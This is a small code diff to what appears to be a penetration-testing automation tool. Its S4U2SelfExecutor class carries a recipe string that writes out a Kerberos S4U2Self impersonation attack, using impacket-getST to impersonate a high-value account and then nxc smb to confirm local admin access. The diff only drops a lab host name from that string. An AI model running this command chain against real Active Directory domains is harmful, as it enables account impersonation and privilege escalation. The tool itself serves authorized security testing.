@@ -40,7 +40,7 @@ class S4U2SelfExecutor(ValidationExecutor):
     eff = frozenset()              # dynamic: local_admin_for(self_host) via chain_eff
     recipe_ref = ("S4U2SELF = impacket-getST -self -impersonate <HVT> -altservice "
                   "cifs/<self_host> <dom>/<computer$> -aesKey/-hashes <key> -> nxc smb "
-                  "<self_host> -k --use-kcache (Pwn3d = local admin; PROVED castelblack)")
+                  "<self_host> -k --use-kcache (Pwn3d = local admin)")
 
     def param_specs(self, ctx: ExecutorContext, finding) -> list[ParamSpec]:
         host = finding.host or ""
